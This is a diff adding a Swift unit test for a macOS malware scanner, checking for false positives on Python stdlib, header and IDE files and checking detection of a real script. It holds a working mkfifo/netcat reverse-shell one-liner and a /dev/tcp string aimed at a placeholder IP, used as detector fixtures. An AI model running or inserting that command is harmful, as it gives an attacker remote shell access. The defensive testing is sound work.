@@ -1326,4 +1326,45 @@ struct MacShieldTests {
         #expect(!ExternalEnginesService.validateYaraRulesText("not valid yara"))
         #expect(!ExternalEnginesService.validateYaraRulesText("rule Broken { condition: true"))
     }
+
+    @Test("v1.6.1 Python 표준 라이브러리(os.py/tarfile.py/pyconfig.h)·Swift 소스·IDE 히스토리 오탐 차단 및 실제 mkfifo 리버스셸 탐지")
+    func testPythonStdlibAndCompiledSourceFalsePositiveFix() throws {
+        let tmpDir = FileManager.default.temporaryDirectory.appendingPathComponent("macshield-v161-\(UUID().uuidString)")
+        try FileManager.default.createDirectory(at: tmpDir, withIntermediateDirectories: true)
+        defer { try? FileManager.default.removeItem(at: tmpDir) }
+
+        let scanner = MalwareScannerService(storageDirectory: tmpDir.appendingPathComponent("vault"))
+
+        // 1. Python stdlib-like file with `os.mkfifo` and `/bin/sh` far apart -> nil (NO false positive!)
+        let pythonStdlibText = """
+        def makedev():
+            pass
+        def mkfifo(path, mode=0o666):
+            return os.mkfifo(path, mode)
+        # ... unrelated lines ...
+        DEFAULT_SHELL = '/bin/sh'
+        """
+        #expect(MalwareScannerService.analyzeScriptHeuristics(content: pythonStdlibText, filePath: "/tmp/custom.py") == nil)
+
+        // 2. C header pyconfig.h with HAVE_MKFIFO and /bin/sh -> nil!
+        let pyconfigFile = tmpDir.appendingPathComponent("pyconfig.h")
+        try "#define HAVE_MKFIFO 1\n#define SHELL \"/bin/sh\"\n".write(to: pyconfigFile, atomically: true, encoding: .utf8)
+        #expect(scanner.scanSingleFile(at: pyconfigFile) == nil)
+
+        // 3. Swift source file containing detection signature strings -> nil!
+        let swiftFile = tmpDir.appendingPathComponent("Detector.swift")
+        try #"let pat = "/dev/tcp/198.51.100.10/4444""#.write(to: swiftFile, atomically: true, encoding: .utf8)
+        #expect(scanner.scanSingleFile(at: swiftFile) == nil)
+
+        // 4. Protected IDE User/History and Python stdlib path detection
+        #expect(MalwareScannerService.isProtectedRuntimeOrIDEPath("/Users/minsu/Library/Application Support/Antigravity IDE/User/History/-56b98dcc/9u2c.swift"))
+        #expect(MalwareScannerService.isProtectedRuntimeOrIDEPath("/Users/minsu/.aside/runtime/python/runtime/lib/python3.15/os.py"))
+        #expect(!MalwareScannerService.isProtectedRuntimeOrIDEPath("/Users/minsu/Downloads/drop.sh"))
+
+        // 5. REAL mkfifo reverse shell in .sh -> STILL caught as .critical!
+        let realMkfifo = "#!/bin/sh\nrm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2>&1 | nc 198.51.100.10 4444 > /tmp/f\n"
+        let mkfifoHit = MalwareScannerService.analyzeScriptHeuristics(content: realMkfifo, filePath: "/tmp/revshell.sh")
+        #expect(mkfifoHit?.threatName == "Backdoor.MacOS.ReverseShell")
+        #expect(mkfifoHit?.severity == .critical)
+    }
 }
